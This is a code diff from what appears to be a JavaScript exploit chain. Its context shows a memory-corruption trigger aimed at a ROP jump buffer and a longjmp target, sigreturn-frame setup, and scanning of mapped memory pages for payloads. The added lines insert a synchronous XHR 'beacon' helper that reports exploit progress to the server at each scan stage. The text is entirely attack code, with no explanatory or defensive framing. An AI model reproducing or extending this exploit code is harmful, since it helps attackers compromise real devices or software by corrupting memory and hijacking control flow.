@@ -2866,6 +2866,15 @@ return;
     p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
 
     probePost('p12fd-grow2', `last=0x${hex32(p12fdLastBH)}${hex32(p12fdLastBL)}`);
+
+    const p12fdSync = (tag, data) => {
+      try {
+        const x = new XMLHttpRequest();
+        x.open('POST', '/beacon/' + tag, false);
+        x.send(String(data));
+      } catch (ignore_sync) {}
+    };
+    p12fdSync('SCAN-B0', 'before-read0');
     const p12fdScans = new Array(P12FD_TOTAL_PAGES);
     const p12fdPayPages = [];
     {
@@ -2875,12 +2884,14 @@ return;
       setupSigCall(SIGRET_NO, stage.backing + UC_OFF);
       triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
       const rd = stage_view.getUint32(RESULT_OFF, true);
+      p12fdSync('SCAN-RD0', 'rd=0x' + hex32(rd));
       if (rd !== 0x4000) { verdict('P12FD_SCAN_READ_FAIL|c=0|res=0x' + hex32(rd), 'fail'); return; }
       for (let j = 0; j < 4; j++) {
         const pg = 0 + j;
         const ss = p12fdScanPage(p12_map_off + j * 0x1000);
         p12fdScans[pg] = ss;
         if (ss.pays > 0) p12fdPayPages.push(pg);
+        p12fdSync('SCAN-PG', 'j=' + j + '|nz=' + ss.nz + '|pays=' + ss.pays);
       }
       probePost('p12fd-scan-progress', 'c=0|payPages=' + p12fdPayPages.length);
     }
@@ -3108,7 +3119,7 @@ return;
         p12fdScans[pg] = ss;
         if (ss.pays > 0) p12fdPayPages.push(pg);
       }
-      probePost('p12fd-scan-progress', 'c=15|payPages=' + p12fdPayPages.length);
+      p12fdSync('SCAN-PROG', 'c=15|payPages=' + p12fdPayPages.length);
     }
     {
       p12_frame(3, p12_scan_fd, stage.backing + p12_map_off, 0x4000, 0, 0, 0);
@@ -3349,7 +3360,7 @@ return;
         p12fdScans[pg] = ss;
         if (ss.pays > 0) p12fdPayPages.push(pg);
       }
-      probePost('p12fd-scan-progress', 'c=31|payPages=' + p12fdPayPages.length);
+      p12fdSync('SCAN-PROG', 'c=31|payPages=' + p12fdPayPages.length);
     }
     {
       p12_frame(3, p12_scan_fd, stage.backing + p12_map_off, 0x4000, 0, 0, 0);
@@ -3590,7 +3601,7 @@ return;
         p12fdScans[pg] = ss;
         if (ss.pays > 0) p12fdPayPages.push(pg);
       }
-      probePost('p12fd-scan-progress', 'c=47|payPages=' + p12fdPayPages.length);
+      p12fdSync('SCAN-PROG', 'c=47|payPages=' + p12fdPayPages.length);
     }
     {
       p12_frame(3, p12_scan_fd, stage.backing + p12_map_off, 0x4000, 0, 0, 0);
@@ -3831,7 +3842,7 @@ return;
         p12fdScans[pg] = ss;
         if (ss.pays > 0) p12fdPayPages.push(pg);
       }
-      probePost('p12fd-scan-progress', 'c=63|payPages=' + p12fdPayPages.length);
+      p12fdSync('SCAN-PROG', 'c=63|payPages=' + p12fdPayPages.length);
     }
     {
       p12_frame(3, p12_scan_fd, stage.backing + p12_map_off, 0x4000, 0, 0, 0);
@@ -4072,7 +4083,7 @@ return;
         p12fdScans[pg] = ss;
         if (ss.pays > 0) p12fdPayPages.push(pg);
       }
-      probePost('p12fd-scan-progress', 'c=79|payPages=' + p12fdPayPages.length);
+      p12fdSync('SCAN-PROG', 'c=79|payPages=' + p12fdPayPages.length);
     }
     {
       p12_frame(3, p12_scan_fd, stage.backing + p12_map_off, 0x4000, 0, 0, 0);
@@ -4313,7 +4324,7 @@ return;
         p12fdScans[pg] = ss;
         if (ss.pays > 0) p12fdPayPages.push(pg);
       }
-      probePost('p12fd-scan-progress', 'c=95|payPages=' + p12fdPayPages.length);
+      p12fdSync('SCAN-PROG', 'c=95|payPages=' + p12fdPayPages.length);
     }
     {
       p12_frame(3, p12_scan_fd, stage.backing + p12_map_off, 0x4000, 0, 0, 0);
@@ -4554,7 +4565,7 @@ return;
         p12fdScans[pg] = ss;
         if (ss.pays > 0) p12fdPayPages.push(pg);
       }
-      probePost('p12fd-scan-progress', 'c=111|payPages=' + p12fdPayPages.length);
+      p12fdSync('SCAN-PROG', 'c=111|payPages=' + p12fdPayPages.length);
     }
     {
       p12_frame(3, p12_scan_fd, stage.backing + p12_map_off, 0x4000, 0, 0, 0);
@@ -4795,7 +4806,7 @@ return;
         p12fdScans[pg] = ss;
         if (ss.pays > 0) p12fdPayPages.push(pg);
       }
-      probePost('p12fd-scan-progress', 'c=127|payPages=' + p12fdPayPages.length);
+      p12fdSync('SCAN-PROG', 'c=127|payPages=' + p12fdPayPages.length);
     }
 
     const p12fdAll = p12fdScans;
